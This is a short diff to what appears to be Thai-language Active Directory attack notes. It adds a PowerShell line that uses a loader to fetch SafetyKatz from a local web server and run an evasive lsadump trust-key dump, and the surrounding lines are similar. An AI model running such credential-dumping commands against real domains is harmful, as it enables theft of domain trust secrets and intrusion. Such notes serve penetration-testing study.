@@ -79,6 +79,11 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-
 C:\Users\Public\Loader.exe -path http://127.0.0.1:8080/SafetyKatz.exe -args "lsadump::evasive-trust /patch" "exit"
 ```
 
+```powershell
+C:\Users\Public\Loader.exe -path http://127.0.0.1:8080/SafetyKatz.exe -args "lsadump::evasive-trust /patch" "exit"
+```
+
+
 หรือ
 
 ```powershell
